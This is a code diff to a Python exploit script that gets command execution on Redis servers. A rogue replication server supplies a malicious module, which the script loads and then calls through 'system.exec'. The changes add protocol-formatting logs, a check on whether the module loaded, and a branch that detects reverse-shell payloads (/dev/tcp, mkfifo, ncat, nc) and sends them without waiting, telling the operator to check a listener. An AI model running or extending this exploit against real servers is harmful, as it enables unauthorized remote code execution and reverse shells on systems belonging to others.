@@ -7,8 +7,33 @@ import logging
 import socket
 import time
 
-logging.basicConfig(stream=sys.stdout, level=logging.INFO, format='>> %(message)s')
+logging.basicConfig(stream=sys.stdout, level=logging.INFO, format='%(message)s')
 DELIMITER = b"\r\n"
+verbose = False
+
+
+def format_resp(data):
+    if not data:
+        return ''
+    if verbose:
+        return repr(data)
+    if data.startswith(b'*'):
+        parts = data.strip().split(DELIMITER)
+        args = [p.decode(errors='replace') for p in parts[2::2] if p]
+        return ' '.join(args)
+    if data.startswith(b'+') or data.startswith(b'-'):
+        return data.strip().decode(errors='replace')
+    if data.startswith(b'$'):
+        offset = data.find(DELIMITER)
+        if offset == -1:
+            return data.decode(errors='replace')
+        size = int(data[1:offset])
+        start = offset + len(DELIMITER)
+        value = data[start:start + size].decode(errors='replace')
+        if len(value) > 100:
+            value = value[:100] + '...'
+        return value
+    return data.strip().decode(errors='replace').replace('\r\n', ' ')
 
 
 class RoguoHandler(socketserver.BaseRequestHandler):
@@ -23,7 +48,7 @@ class RoguoHandler(socketserver.BaseRequestHandler):
     def handle(self):
         while True:
             data = self.request.recv(1024)
-            logging.info("receive data: %r", data)
+            logging.info("<< %s", format_resp(data))
             arr = self.decode(data)
             if arr[0].startswith(b'PING'):
                 self.request.sendall(b'+PONG' + DELIMITER)
@@ -56,12 +81,12 @@ class RedisClient(object):
     def send(self, data):
         data = self.encode(data)
         self.client.send(data)
-        logging.info("send data: %r", data)
+        logging.info(">> %s", format_resp(data))
         return self.recv()
 
     def recv(self, count=65535):
         data = self.client.recv(count)
-        logging.info("receive data: %r", data)
+        logging.info("<< %s", format_resp(data))
         return data
 
     def encode(self, data):
@@ -107,13 +132,22 @@ def exploit(rhost, rport, lhost, lport, expfile, command, auth):
     server.handle_request()
     time.sleep(2)
 
-    client.send([b'MODULE', b'LOAD', b'./exp.so'])
+    load_resp = client.send([b'MODULE', b'LOAD', b'./exp.so'])
+    if b'+OK' in load_resp:
+        logging.info("[+] Module loaded successfully")
+    elif b'ERR' in load_resp:
+        logging.info("[!] MODULE LOAD failed — trying system.exec anyway (may already be loaded)")
     client.send([b'SLAVEOF', b'NO', b'ONE'])
     client.send([b'CONFIG', b'SET', b'dbfilename', b'dump.rdb'])
-    resp = client.send([b'system.exec', command])
-    print(decode_command_line(resp))
 
-    client.send([b'MODULE', b'UNLOAD', b'system'])
+    is_shell = any(x in command for x in [b'/dev/tcp', b'/dev/udp', b'mkfifo', b'ncat', b'nc '])
+    if is_shell:
+        client.client.send(client.encode([b'system.exec', command]))
+        print("[+] Reverse shell payload sent — check your listener")
+    else:
+        resp = client.send([b'system.exec', command])
+        print(decode_command_line(resp))
+        client.send([b'MODULE', b'UNLOAD', b'system'])
 
 
 def main():
@@ -129,7 +163,12 @@ def main():
     parser.add_argument('-c', '--command', type=str, help='Command that you want to execute', default='id')
 
     parser.add_argument("-a", "--auth", dest="auth", type=str, help="redis password")
+    parser.add_argument("-v", "--verbose", action="store_true", help="show protocol debug output")
     options = parser.parse_args()
+
+    global verbose
+    if options.verbose:
+        verbose = True
 
     filename = options.file
     if not os.path.exists(filename):
